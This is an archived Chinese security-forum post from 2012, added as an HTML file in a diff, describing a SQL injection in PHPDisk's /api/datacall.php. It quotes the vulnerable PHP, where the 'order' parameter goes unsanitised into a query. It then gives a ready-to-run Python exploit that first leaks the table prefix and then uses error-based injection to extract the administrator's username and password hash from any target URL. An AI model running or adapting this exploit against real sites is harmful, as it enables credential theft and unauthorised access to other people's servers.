@@ -1,0 +1,188 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>phpdisk 注入</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>phpdisk 注入</h1>
+
+<div class="meta">
+
+作者：Cond0r
+
+<br>
+
+发布时间：2012-06-18 18:48:46
+
+<br>
+
+浏览：5866
+
+&nbsp;&nbsp;
+
+评论：14
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">phpdisk 注入</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-06-18 18:48:46</span>
+<span class="meta_comments"><a href="articles-20422.html#comments">14</a></span>
+                        <span class="meta_author"><a href="members-profile-5210.html" title="Cond0r" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Cond0r</a></span>
+                        <span class="meta_eyes">5866</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+版本 不确定 反正我6.5 6.0都能射。。<br>
+/api/datacall.php<br>
+毫无技术含量 纯属为了引动大家的发帖热潮<br>
+神马土司被天朝接管都是浮云<div id="code0"><pre><code class="php">$type = trim(gpc('type','G',''));<br>
+$order = trim(gpc('order','G','')); //获取参数<br>
+$by = trim(gpc('by','G',''));<br>
+$limit = (int)gpc('limit','G',0);<br>
+<br>
+if(!$type || !$order || !$by || !$limit){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; echo 'PHPDisk Datacall Parameter is null or Error!';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; exit;<br>
+}<br>
+$filter_arr = array('select','delete','update','insert');<br>
+for($i=0;$i&lt;count($filter_arr);$i++){<br>
+&nbsp;&nbsp;if(strpos($order,strtolower($filter_arr[$i]))!==false){<br>
+&nbsp; &nbsp; die('PHPDisk Datacall Parameter Error!');<br>
+&nbsp;&nbsp;}<br>
+}<br>
+<br>
+if($type=='user'){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; echo '&lt;ul&gt;'.LF;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $q = $db-&gt;query("select username,userid from {$tpf}users order by $order $by limit $limit"); //你懂的,<br>
+&nbsp; &nbsp; &nbsp; &nbsp; while ($rs = $db-&gt;fetch_array($q)) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; echo '&lt;li&gt;&lt;a href="'.$settings['phpdisk_url'].urr("space","username=".rawurlencode($rs['username'])).'" target="_blank"&gt;'.$rs['username'].'&lt;/a&gt;&lt;/li&gt;'.LF;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; echo '&lt;/ul&gt;'.LF;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $db-&gt;free($q);</code></pre></div>版本 不确定 反正我6.5 6.0都能射。。<br>
+/api/datacall.php<br>
+<br>
+exp:<div id="code1"><pre><code class="py">#!/usr/bin/python<br>
+#coding=utf-8<br>
+import urllib<br>
+import sys<br>
+def qz(url):<br>
+&nbsp; &nbsp; &nbsp; &nbsp; fp=urllib.urlopen(url+"//api/datacall.php?type=user&amp;order=12'&amp;by=and 1=1&amp;limit=1")<br>
+&nbsp; &nbsp; &nbsp; &nbsp; data=fp.read()<br>
+&nbsp; &nbsp; &nbsp; &nbsp; return data.split("select username,userid from ")[1].split("_users ")[0]<br>
+<br>
+#print qz("http://127.0.0.1/www/disk/")<br>
+<br>
+if len(sys.argv) !=1:<br>
+&nbsp; &nbsp; &nbsp; &nbsp; host=sys.argv[1]<br>
+&nbsp; &nbsp; &nbsp; &nbsp; qz=qz(host)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; fp=urllib.urlopen(host+"//api/datacall.php?type=user&amp;order=1%20and(select%201%20from(select%20count(*),concat((select%20(select%20(select%20concat(0x27,0x7e,"+qz+"_users.username,0x27,0x7e,"+qz+"_users.password,0x27,0x7e)%20from%20"+qz+"_users%20where%20userid=1%20limit%200,1))%20from%20information_schema.tables%20limit%200,1),floor(rand(0)*2))x%20from%20information_schema.tables%20group%20by%20x)a)%20and%201=1%23"+"&amp;by=and 1=1&amp;limit=1")<br>
+&nbsp; &nbsp; &nbsp; &nbsp; data=fp.read()<br>
+&nbsp; &nbsp; &nbsp; &nbsp; #print data<br>
+&nbsp; &nbsp; &nbsp; &nbsp; try:<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; print "[*]Username: "+data.split("'~")[1]<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; print "[*]Password: "+data.split("'~")[2]<br>
+&nbsp; &nbsp; &nbsp; &nbsp; except:<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; print "[#]Error!"<br>
+else:<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; print "[#]Usage Exp.py [url]http://127.0.0.1[/url]"</code></pre></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/52/10_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5210.html"><span class="gif_rain" style="color: #FF0478; text-shadow: 2px 2px 5px #007CFF; font-weight: 800;">Cond0r</span></a><span class="posts">136篇文章</span><span class="posts">1277篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
